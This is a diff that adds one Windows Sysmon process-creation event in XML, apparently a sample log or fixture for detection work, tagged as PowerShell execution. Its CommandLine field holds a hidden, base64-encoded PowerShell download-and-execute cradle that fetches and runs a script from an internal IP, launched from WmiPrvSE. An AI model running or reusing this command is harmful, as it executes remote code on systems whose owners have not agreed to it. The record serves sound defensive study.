@@ -1,0 +1,43 @@
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2026-07-04T03:08:44.5521903Z" />
+    <EventRecordID>185992</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="2648" ThreadID="3912" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>WKSTN-07.corp.example.com</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">technique_id=T1059.001,technique_name=PowerShell</Data>
+    <Data Name="UtcTime">2026-07-04 03:08:44.549</Data>
+    <Data Name="ProcessGuid">{a1b2c3d4-b93c-668d-c201-000000000900}</Data>
+    <Data Name="ProcessId">3344</Data>
+    <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.19041.3636 (WinBuild.160101.0800)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft&#xAE; Windows&#xAE; Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvADEAOQAyAC4AMQA2ADgALgAyAC4AMQAzADQALwBhAC4AcABzADEAJwApAA==</Data>
+    <Data Name="CurrentDirectory">C:\Windows\system32\</Data>
+    <Data Name="User">CORP\svc-backup</Data>
+    <Data Name="LogonGuid">{a1b2c3d4-b8f0-668d-9f3a-050000000000}</Data>
+    <Data Name="LogonId">0x3a9f05</Data>
+    <Data Name="TerminalSessionId">0</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=E3D2C1B0A9F8E7D6C5B4A3F2E1D0C9B8,SHA256=B7C6D5E4F3A2B1C0D9E8F7A6B5C4D3E2F1A0B9C8D7E6F5A4B3C2D1E0F9A8B7C6</Data>
+    <Data Name="ParentProcessGuid">{a1b2c3d4-b7a1-668d-8d01-000000000900}</Data>
+    <Data Name="ParentProcessId">6128</Data>
+    <Data Name="ParentImage">C:\Windows\System32\wbem\WmiPrvSE.exe</Data>
+    <Data Name="ParentCommandLine">C:\Windows\system32\wbem\wmiprvse.exe -secured -Embedding</Data>
+    <Data Name="ParentUser">NT AUTHORITY\NETWORK SERVICE</Data>
+  </EventData>
+</Event>
